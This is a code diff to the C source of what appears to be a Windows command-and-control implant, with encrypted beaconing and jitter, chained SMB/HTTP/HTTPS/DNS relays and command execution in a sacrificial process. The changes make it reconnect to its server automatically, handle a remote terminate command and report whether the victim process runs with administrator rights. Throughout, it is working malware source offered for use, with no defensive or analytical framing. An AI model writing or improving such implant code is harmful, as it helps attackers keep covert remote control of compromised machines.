@@ -48,6 +48,8 @@ enum {
 #define MAX_PACKET_LEN (PACKET_HEAD + sizeof(((PACKET_DRAGON*)0)->payload))
 
 CRITICAL_SECTION send_mutex;
+CRITICAL_SECTION route_send_mutex; /* separate mutex for downstream/route sends
+                                      to prevent deadlock in all-SMB chains */
 
 char current_id[ID_LEN] = {0};
 char father_id[ID_LEN] = {0};
@@ -232,6 +234,7 @@ void smb_set_padding(uint16_t pad_min, uint16_t pad_max);
 static uint16_t g_beacon_interval_s = BEACON_INTERVAL;
 static uint8_t  g_jitter_pct        = JITTER_PCT;
 static uint16_t g_reconnect_delay_ms = RECONNECT_DELAY_MS;
+static volatile int g_conn_alive     = 0;  /* 1 while connected, 0 on disconnect */
 
 /* -------------------------------------------------------------------
  * build_local_profile - populates a malleable_profile_t from
@@ -310,14 +313,21 @@ int serialize_packet(PACKET_DRAGON *p, char *buffer) {
 int deserialize_packet(PACKET_DRAGON *p, char *buffer) {
     if (!p || !buffer) return -1;
     memcpy(p->opCode, buffer, OPCODE_LEN);
+    p->opCode[OPCODE_LEN - 1] = '\0';  /* ensure NUL-terminated */
     uint16_t payload_size_net;
     memcpy(&payload_size_net, buffer + 6, sizeof(payload_size_net));
     p->payload_size = ntohs(payload_size_net);
-    if (p->payload_size > sizeof p->payload) return -1;
+    if (p->payload_size > sizeof(p->payload) - 1) {
+        fprintf(stderr, "[WARN] payload_size %u exceeds buffer, truncating\n",
+                p->payload_size);
+        p->payload_size = (uint16_t)(sizeof(p->payload) - 1);
+    }
     p->target_level = (uint8_t)buffer[8];
     memcpy(p->target_id, buffer + 9, ID_LEN);
     p->target_id[ID_LEN - 1] = '\0';
-    memcpy(p->payload, buffer + 9 + ID_LEN, p->payload_size);
+    memset(p->payload, 0, sizeof(p->payload));
+    if (p->payload_size > 0)
+        memcpy(p->payload, buffer + 9 + ID_LEN, p->payload_size);
     return 0;
 }
 
@@ -340,6 +350,10 @@ int send_packet(
         uint8_t ck[KEY_LEN],
         uint64_t *epoch)
 {
+    if (!conn || !trans || !packet) {
+        fprintf(stderr, "[send_packet] NULL argument\n");
+        return -1;
+    }
     uint8_t plain[PLAINTEXT_SIZE] = {0};
     serialize_packet(packet, (char*)plain);
 
@@ -384,6 +398,10 @@ int send_packet_simple(
         const uint8_t iv[NONCE_LEN],
         dr_ctr_t *tx_ctr)
 {
+    if (!conn || !trans || !packet) {
+        fprintf(stderr, "[send_packet_simple] NULL argument\n");
+        return -1;
+    }
     uint8_t plain[PLAINTEXT_SIZE] = {0};
     serialize_packet(packet, (char*)plain);
 
@@ -449,15 +467,19 @@ static int send_profile(transport_conn_t *conn, transport_t *trans,
  * ====================================================================== */
 
 int send_packet_route(PACKET_DRAGON *packet, RouteTable *route) {
+    if (!route || !route->conn || !route->trans) {
+        fprintf(stderr, "[send_packet_route] NULL route/conn/trans\n");
+        return -1;
+    }
     uint8_t plain[PLAINTEXT_SIZE] = {0};
     serialize_packet(packet, (char *)plain);
 
     uint8_t wire[WIRE_FRAME_SIZE];
-    EnterCriticalSection(&send_mutex);
+    EnterCriticalSection(&route_send_mutex);
     if (dragon_encrypt_frame(route->key_enc, route->base_iv,
                              route->tx_ctr, plain, wire) != 0) {
         fprintf(stderr, "[CRYPTO] encrypt failed (route)\n");
-        LeaveCriticalSection(&send_mutex);
+        LeaveCriticalSection(&route_send_mutex);
         return -1;
     }
     size_t sent = 0;
@@ -465,12 +487,12 @@ int send_packet_route(PACKET_DRAGON *packet, RouteTable *route) {
         int n = route->trans->send(route->conn,
                 (const char*)wire + sent, WIRE_FRAME_SIZE - sent);
         if (n <= 0) {
-            LeaveCriticalSection(&send_mutex);
+            LeaveCriticalSection(&route_send_mutex);
             return -1;
         }
         sent += (size_t)n;
     }
-    LeaveCriticalSection(&send_mutex);
+    LeaveCriticalSection(&route_send_mutex);
     return 0;
 }
 
@@ -487,6 +509,11 @@ int send_packet_route(PACKET_DRAGON *packet, RouteTable *route) {
 int two_layer_send(transport_conn_t *conn, transport_t *trans,
                           const char *op, const void *buf, uint16_t len)
 {
+    if (!conn || !trans) {
+        fprintf(stderr, "[two_layer_send] NULL conn/trans, dropping %s packet\n",
+                op ? op : "?");
+        return -1;
+    }
     const size_t BLOB_OVERHEAD = TAG_LEN + CTR_HDR;
     if (len + BLOB_OVERHEAD > sizeof(((PACKET_DRAGON*)0)->payload))
         return -1;
@@ -948,16 +975,21 @@ DWORD WINAPI sendBeacons(LPVOID data) {
     BEACON_CTX *ctx  = (BEACON_CTX*)data;
     transport_conn_t *conn  = ctx->conn;
     transport_t      *trans = ctx->trans;
-    while (1) {
+    free(ctx);  /* no longer needed after extracting fields */
+    while (g_conn_alive) {
         int base_ms = g_beacon_interval_s * 1000;
         int jitter_range = (base_ms * g_jitter_pct) / 100;
         int jitter = jitter_range > 0
             ? (int)(randombytes_uniform((uint32_t)(2 * jitter_range + 1))) - jitter_range
             : 0;
         Sleep(base_ms + jitter);
-        if (two_layer_send(conn, trans, "0x01", NULL, 0) != 0)
+        if (!g_conn_alive) break;
+        if (two_layer_send(conn, trans, "0x01", NULL, 0) != 0) {
             printf("[ERROR] beacon send failed\n");
+            break;
+        }
     }
+    printf("[BEACON] thread exiting\n");
     return 0;
 }
 
@@ -1368,6 +1400,29 @@ DWORD WINAPI listener_thread(LPVOID arg) {
         }
  
         /* -- Cleanup after the disconnection of the child -- */
+
+        /* Remove the route entry BEFORE closing the connection so that
+         * receiveFromServer cannot forward through a freed conn / counters.
+         * The route's tx_ctr and rx_ctr are the same pointers as
+         * pending->tx_ctr / rx_ctr, so we do NOT free them here — the
+         * pending cleanup below takes care of that. */
+        EnterCriticalSection(&routing_table_mutex);
+        {
+            RouteTable **pp = &routing_table;
+            while (*pp) {
+                if ((*pp)->conn == conn) {
+                    RouteTable *dead = *pp;
+                    *pp = dead->next;
+                    /* do NOT free dead->tx_ctr / rx_ctr — owned by pending */
+                    free(dead);
+                    printf("[LISTENER] route entry removed for child\n");
+                    break;
+                }
+                pp = &(*pp)->next;
+            }
+        }
+        LeaveCriticalSection(&routing_table_mutex);
+
         node->trans->close(conn);
         node->client_conn = NULL;
         DeleteCriticalSection(&pending->mu);
@@ -1502,6 +1557,7 @@ static void exec_native_in_sacrificial(ExecMemCtx *ctx)
     SECURITY_ATTRIBUTES sa = {sizeof sa, NULL, TRUE};
     if (!CreatePipe(&hRead, &hWrite, &sa, 0)) {
         printf("[EXEC] CreatePipe failed: %lu\n", GetLastError());
+        two_layer_send(ctx->conn, ctx->trans, "0x02", NULL, 0);
         return;
     }
     SetHandleInformation(hRead, HANDLE_FLAG_INHERIT, 0);
@@ -1530,6 +1586,7 @@ static void exec_native_in_sacrificial(ExecMemCtx *ctx)
                         NULL, NULL, &si, &pi)) {
         printf("[EXEC] CreateProcess failed: %lu\n", GetLastError());
         CloseHandle(hRead); CloseHandle(hWrite);
+        two_layer_send(ctx->conn, ctx->trans, "0x02", NULL, 0);
         return;
     }
     CloseHandle(hWrite); hWrite = NULL;
@@ -1616,7 +1673,6 @@ static void exec_native_in_sacrificial(ExecMemCtx *ctx)
     printf("[EXEC] reader completed\n");
     CloseHandle(hReader);
 
-    two_layer_send(ctx->conn, ctx->trans, "0x02", NULL, 0);
     printf("[EXEC] Execution completed\n");
 
 cleanup:
@@ -1626,6 +1682,8 @@ cleanup:
     CloseHandle(pi.hThread);
     if (hRead)  CloseHandle(hRead);
     if (hWrite) CloseHandle(hWrite);
+    two_layer_send(ctx->conn, ctx->trans, "0x02", NULL, 0);
+    printf("[EXEC-NATIVE] terminator sent\n");
 }
 
 /* =========================================================================
@@ -1694,9 +1752,8 @@ DWORD WINAPI receiveFromServer(LPVOID data) {
                                         &rx_epoch, &last_rx_ctr);
  
         if (recv_result != 0) {
-            printf("[ERROR] recv failed, retrying...\n");
-            Sleep(1000);
-            continue;
+            printf("[ERROR] recv failed — connection lost\n");
+            break;  /* exit recv loop so reconnection can proceed */
         }
  
         printf("[DEBUG] Rx opCode=%s size=%d level=%d\n",
@@ -2038,8 +2095,47 @@ DWORD WINAPI receiveFromServer(LPVOID data) {
                     g_pe_args_done = 0;
                 }
             }
+
+            /* -- DISCONNECT / TERMINATE -- */
+            else if (strncmp(received_packet.opCode, "0x04", OPCODE_LEN) == 0) {
+                printf("[DISCONNECT] Received terminate signal from server\n");
+
+                /* close all child routes */
+                EnterCriticalSection(&routing_table_mutex);
+                RouteTable *rt = routing_table;
+                while (rt) {
+                    RouteTable *next_rt = rt->next;
+                    if (rt->conn && rt->trans)
+                        rt->trans->close(rt->conn);
+                    free(rt);
+                    rt = next_rt;
+                }
+                routing_table = NULL;
+                LeaveCriticalSection(&routing_table_mutex);
+
+                /* close all listeners */
+                EnterCriticalSection(&listener_list_mutex);
+                ListenerNode *ln = listener_list;
+                while (ln) {
+                    ListenerNode *next_ln = ln->next;
+                    if (ln->listen_fd > 0) {
+                        closesocket(ln->listen_fd);
+                        ln->listen_fd = -1;
+                    }
+                    if (ln->client_conn && ln->trans)
+                        ln->trans->close(ln->client_conn);
+                    ln = next_ln;
+                }
+                listener_list = NULL;
+                LeaveCriticalSection(&listener_list_mutex);
+
+                /* close server connection and exit */
+                if (server_conn && server_trans)
+                    server_trans->close(server_conn);
+                ExitProcess(0);
+            }
         }
- 
+
         /* -- Packet not fo me: routing / forwarding -- */
         else {
  
@@ -2186,7 +2282,75 @@ DWORD WINAPI receiveFromServer(LPVOID data) {
             }
         }
     }
+
+    /* connection lost — clean up any in-flight PE transfer */
+    if (g_pe_buf) { free(g_pe_buf); g_pe_buf = NULL; }
+    g_pe_size = 0;
+    g_pe_received = 0;
+    g_pe_conn = NULL;
+    g_pe_trans = NULL;
+
+    /* clean up stale upload state */
+    if (g_upload_fp) { fclose(g_upload_fp); g_upload_fp = NULL; }
+
+    /* close all child routes — they depend on the now-dead connection */
+    EnterCriticalSection(&routing_table_mutex);
+    {
+        RouteTable *rt = routing_table;
+        while (rt) {
+            RouteTable *next_rt = rt->next;
+            if (rt->conn && rt->trans)
+                rt->trans->close(rt->conn);
+            free(rt);
+            rt = next_rt;
+        }
+        routing_table = NULL;
+    }
+    LeaveCriticalSection(&routing_table_mutex);
+
+    /* close all listeners */
+    EnterCriticalSection(&listener_list_mutex);
+    {
+        ListenerNode *ln = listener_list;
+        while (ln) {
+            ListenerNode *next_ln = ln->next;
+            if (ln->listen_fd > 0) {
+                closesocket(ln->listen_fd);
+                ln->listen_fd = -1;
+            }
+            if (ln->client_conn && ln->trans)
+                ln->trans->close(ln->client_conn);
+            ln = next_ln;
+        }
+        listener_list = NULL;
+    }
+    LeaveCriticalSection(&listener_list_mutex);
+
+    printf("[RECV] thread exiting — connection lost\n");
     return 0;
+}
+
+/* =========================================================================
+ * check_admin
+ *
+ * Returns 1 if the current process runs elevated (admin), 0 otherwise.
+ * Uses token elevation info so it works on UAC-enabled systems.
+ * ====================================================================== */
+
+static int check_admin(void)
+{
+    HANDLE token = NULL;
+    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &token))
+        return 0;
+
+    TOKEN_ELEVATION elev;
+    DWORD sz = sizeof(elev);
+    int result = 0;
+    if (GetTokenInformation(token, TokenElevation, &elev, sizeof(elev), &sz))
+        result = (elev.TokenIsElevated != 0);
+
+    CloseHandle(token);
+    return result;
 }
 
 /* =========================================================================
@@ -2303,10 +2467,10 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
                                         key_enc_father, base_iv_father) != 0) {
                 http_set_hs_mode(conn, 0);
                 printf("[CRYPTO] HTTP handshake with father failed\n");
-                trans->close(conn); WSACleanup(); return;
+                trans->close(conn); return;
             }
             http_set_hs_mode(conn, 0);
-        } else if (IS_HTTPS) {     
+        } else if (IS_HTTPS) {
         printf("[DEBUG] IS_HTTPS: active hs_mode\n"); fflush(stdout);
         https_set_hs_mode(conn, 1);
         printf("[DEBUG] IS_HTTPS: call dragon_handshake_http_child\n"); fflush(stdout);
@@ -2314,7 +2478,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
                                         key_enc_father, base_iv_father) != 0) {
             https_set_hs_mode(conn, 0);
             printf("[CRYPTO] HTTPS handshake with father failed\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         printf("[DEBUG] IS_HTTPS: handshake ok\n"); fflush(stdout);
         https_set_hs_mode(conn, 0);
@@ -2323,7 +2487,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
                                              key_enc_father,
                                              base_iv_father) != 0) {
                 printf("[CRYPTO] handshake with father failed\n");
-                trans->close(conn); WSACleanup(); return;
+                trans->close(conn); return;
             }
         }
 
@@ -2333,7 +2497,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (send_profile(conn, trans, key_enc_father, base_iv_father,
                          &tx_ctr_father, NULL, NULL, 1) != 0) {
             printf("[ERROR] Failed to send profile to father\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
         /* Received father_id (0x00) */
@@ -2342,16 +2506,16 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
             || strncmp(packet.opCode, "0x00", OPCODE_LEN) != 0)
         {
             printf("[ERROR] Failed to receive father ID\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         printf("0x00 with father ID received\n");
         snprintf(father_id, ID_LEN, "%s", packet.payload);
 
-        /* Send MAC|father_id|listener_name to the server (through father) */
+        /* Send MAC|father_id|listener_name|admin to the server (through father) */
         memset(&packet, 0, sizeof(packet));
         get_socket_mac_address(conn, trans, mac_address);
-        snprintf(payload, sizeof(payload), "%s|%s|%s",
-                 mac_address, father_id, FATHER_LISTENER_NAME);
+        snprintf(payload, sizeof(payload), "%s|%s|%s|%d",
+                 mac_address, father_id, FATHER_LISTENER_NAME, check_admin());
         snprintf(packet.opCode, OPCODE_LEN, "%s", "0x00");
         snprintf(packet.payload, sizeof(packet.payload), "%s", payload);
         packet.payload_size = (uint16_t)strlen(packet.payload);
@@ -2360,7 +2524,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (send_packet_simple(conn, trans, &packet,
                         key_enc_father, base_iv_father, &tx_ctr_father) < 0) {
             printf("[ERROR] Failed to send init to server (via father)\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         printf("0x00 send to the father mac|id|port\n");
 
@@ -2378,7 +2542,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (send_packet_simple(conn, trans, &hs_relay,
                         key_enc_father, base_iv_father, &tx_ctr_father) < 0) {
             printf("[ERROR] Failed to send ephemeral pubkey\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
         /* Receive ACK 0x11 */
@@ -2388,14 +2552,14 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
             || strncmp(packet.opCode, "0x11", OPCODE_LEN) != 0)
         {
             printf("[ERROR] Failed to receive handshake response\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
         /* Derives keys with the server */
         uint8_t shared[32];
         if (crypto_scalarmult(shared, sub_cli_priv, SERVER_PUB) != 0) {
             printf("[CRYPTO] Shared secret generation failed\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         uint8_t km[64];
         crypto_kdf_derive_from_key(km, 64, 0x01, "DRAGONHS", shared);
@@ -2419,7 +2583,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
 
         if (consume_handshake_blob(&packet) != 0) {
             printf("[ERROR] Failed consume blob 0x11\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
         /* Send 0x13 (ready to receive ID) */
@@ -2431,7 +2595,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (send_packet_simple(conn, trans, &confirm,
                         key_enc_father, base_iv_father, &tx_ctr_father) < 0) {
             printf("[ERROR] Failed to send 0x13\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
         /* Receive 0x12 with client_id */
@@ -2441,11 +2605,11 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
             || strncmp(packet.opCode, "0x12", OPCODE_LEN) != 0)
         {
             printf("[ERROR] Failed to receive client ID\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         if (consume_handshake_blob(&packet) != 0) {
             printf("[ERROR] Failed consume blob 0x12\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         snprintf(current_id, ID_LEN, "%s", packet.target_id);
         printf("[INFO] Assigned client ID: %s\n", current_id);
@@ -2465,7 +2629,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
             if (IS_HTTP) http_set_hs_mode(conn, 0);
             if (IS_HTTPS) https_set_hs_mode(conn, 0);
             printf("[CRYPTO] handshake with server failed\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         dragon_derive_keys(ke, bi, ck, 0, key_tx, iv_tx, ck_tx, key_rx, iv_rx, ck_rx);
         sodium_memzero(ke, KEY_LEN);
@@ -2483,12 +2647,13 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (send_profile(conn, trans, key_tx, iv_tx, &tx_ctr,
                          ck_tx, &tx_epoch, 0) != 0) {
             printf("[ERROR] Failed to send profile to server\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
-        /* Send init (MAC||listener_name) */
+        /* Send init (MAC||listener_name|admin) */
         get_socket_mac_address(conn, trans, mac_address);
-        snprintf(payload, sizeof(payload), "%s||%s", mac_address, FATHER_LISTENER_NAME);
+        snprintf(payload, sizeof(payload), "%s||%s|%d",
+                 mac_address, FATHER_LISTENER_NAME, check_admin());
 
         memset(&packet, 0, sizeof(packet));
         snprintf(packet.opCode, OPCODE_LEN, "%s", "0x00");
@@ -2499,7 +2664,7 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (send_packet(conn, trans, &packet,
                         key_tx, iv_tx, &tx_ctr, ck_tx, &tx_epoch) < 0) {
             printf("[ERROR] Failed to send init to server\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
 
         /* Receive client_id */
@@ -2507,11 +2672,14 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
         if (receive_packet(conn, trans, &packet,
                            key_rx, iv_rx, ck_rx, &rx_epoch, &last_rx_ctr) != 0) {
             printf("[ERROR] Failed to receive client ID\n");
-            trans->close(conn); WSACleanup(); return;
+            trans->close(conn); return;
         }
         snprintf(current_id, ID_LEN, "%s", packet.target_id);
         printf("[INFO] Assigned client ID: %s\n", current_id);
     }
+
+    /* signal beacon thread that the connection is alive */
+    g_conn_alive = 1;
 
     /* Run thread for receiving */
     ThreadConn *ctx = malloc(sizeof(ThreadConn));
@@ -2519,15 +2687,22 @@ void handle_connection(transport_conn_t *conn, transport_t *trans) {
     ctx->trans = trans;
     HANDLE threadReceive = CreateThread(NULL, 0, receiveFromServer,
                                         (LPVOID)ctx, 0, NULL);
-    
+
     BEACON_CTX *bctx = malloc(sizeof(BEACON_CTX));
     bctx->conn  = conn;
     bctx->trans = trans;
     HANDLE threadBeacon = CreateThread(NULL, 0, sendBeacons,
                                         (LPVOID)bctx, 0, NULL);
-    if (threadBeacon) CloseHandle(threadBeacon);
-    
+
     WaitForSingleObject(threadReceive, INFINITE);
+
+    /* connection lost — stop beacon thread */
+    g_conn_alive = 0;
+    /* wait a bit for beacon to notice and exit */
+    if (threadBeacon) {
+        WaitForSingleObject(threadBeacon, 3000);
+        CloseHandle(threadBeacon);
+    }
 }
 
 /* =========================================================================
@@ -2573,6 +2748,18 @@ static void http_beacon_loop(transport_conn_t *conn, transport_t *trans)
 
 int main(void) {
 
+    /* disable QuickEdit mode so console clicks do not block stdout
+       and stall relay threads */
+    HANDLE hConsole = GetStdHandle(STD_INPUT_HANDLE);
+    if (hConsole != INVALID_HANDLE_VALUE) {
+        DWORD mode = 0;
+        if (GetConsoleMode(hConsole, &mode)) {
+            mode &= ~ENABLE_QUICK_EDIT_MODE;
+            mode |= ENABLE_EXTENDED_FLAGS;
+            SetConsoleMode(hConsole, mode);
+        }
+    }
+
     WSADATA wsaData;
     if (WSAStartup(MAKEWORD(2, 2), &wsaData) != 0) {
         printf("WSAStartup failed.\n");
@@ -2584,6 +2771,7 @@ int main(void) {
     }
 
     InitializeCriticalSection(&send_mutex);
+    InitializeCriticalSection(&route_send_mutex);
     InitializeCriticalSection(&listener_list_mutex);
     InitializeCriticalSection(&routing_table_mutex);
     InitializeCriticalSection(&ctr_mutex);
@@ -2643,10 +2831,43 @@ int main(void) {
     } else if (IS_DNS) {
         printf("[DNS] starting DNS mode\n");
         handle_connection(upstream_conn, upstream_trans);
-        upstream_trans->close(upstream_conn);
+
+        /* reconnection loop for DNS */
+        while (1) {
+            printf("[DNS] connection lost, reconnecting in %ums...\n",
+                   (unsigned)g_reconnect_delay_ms);
+            Sleep(g_reconnect_delay_ms);
+
+            const char *host = (LEVEL_CLIENT == 1) ? SERVER_IP  : FATHER_IP;
+            int         port = (LEVEL_CLIENT == 1) ? SERVER_PORT : FATHER_PORT;
+
+            upstream_conn = upstream_trans->connect(host, port);
+            if (!upstream_conn) { printf("[DNS] reconnect failed\n"); continue; }
+
+            handle_connection(upstream_conn, upstream_trans);
+        }
     } else {
+        /* TCP / SMB */
         handle_connection(upstream_conn, upstream_trans);
-        upstream_trans->close(upstream_conn);
+
+        /* reconnection loop */
+        while (1) {
+            printf("[%s] connection lost, reconnecting in %ums...\n",
+                   upstream_trans->name ? upstream_trans->name : "TCP",
+                   (unsigned)g_reconnect_delay_ms);
+            Sleep(g_reconnect_delay_ms);
+
+            const char *host = (LEVEL_CLIENT == 1) ? SERVER_IP  : FATHER_IP;
+            int         port = (LEVEL_CLIENT == 1) ? SERVER_PORT : FATHER_PORT;
+
+            upstream_conn = upstream_trans->connect(host, port);
+            if (!upstream_conn) {
+                printf("[RECONNECT] reconnect failed\n");
+                continue;
+            }
+
+            handle_connection(upstream_conn, upstream_trans);
+        }
     }
 
     DeleteCriticalSection(&send_mutex);
